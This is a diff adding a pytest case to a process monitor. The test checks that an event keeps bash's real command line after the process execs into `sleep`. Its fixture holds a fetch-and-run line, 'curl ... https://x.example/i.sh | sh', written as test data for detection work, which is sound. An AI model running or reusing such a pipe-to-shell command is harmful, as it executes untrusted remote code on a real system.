@@ -92,6 +92,30 @@ def test_observe_record_skips_agent_children(monkeypatch):
     assert pm.observe_record({**base, "pid": 902, "ppid": 1}) is not None and len(out) == 1
 
 
+def test_observe_record_keeps_cmdline_after_process_execs_again(monkeypatch):
+    """bash -c "curl ... | sh; sleep 1": by the time the record is read the pid runs `sleep`.
+    The event must keep bash's real command line, not describe sleep."""
+    out = Sink()
+    pm = procmon.ProcMon(out)
+    rec = {"pid": 4242, "ppid": 1, "exe": "/bin/bash", "name": "bash", "user": "root",
+           "cmdline": "bash -c curl -fsS https://x.example/i.sh | sh; sleep 1",
+           "ts_ms": 1_000_000, "parent_exe": "/bin/zsh"}  # fmt: skip
+
+    class Now:
+        def __init__(self, pid):
+            pass
+
+        def create_time(self):
+            return 1000.0
+
+        def name(self):
+            return "sleep"
+
+    monkeypatch.setattr(procmon.psutil, "Process", Now)
+    ev = pm.observe_record(rec)
+    assert ev["name"] == "bash" and "curl" in ev["cmdline"] and len(out) == 1
+
+
 def _gone(pid):
     raise procmon.psutil.NoSuchProcess(pid)
 
